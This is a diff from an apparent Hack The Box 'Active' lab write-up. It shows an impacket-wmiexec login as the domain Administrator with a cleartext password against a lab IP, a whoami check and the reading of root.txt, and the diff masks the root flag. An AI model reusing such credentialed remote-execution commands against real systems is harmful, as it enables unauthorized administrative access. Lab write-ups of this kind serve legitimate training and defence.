@@ -104,7 +104,7 @@ impacket-wmiexec active.htb/Administrator:'Ticketmaster1968'@10.129.29.205
 C:\>whoami
 # active\administrator
 C:\Users\Administrator\Desktop>type root.txt
-# 53ed3a7446a82639f81e7cea10d6f0b9
+# 53ed3***************************
 ```
 
 ## What a defender should have caught
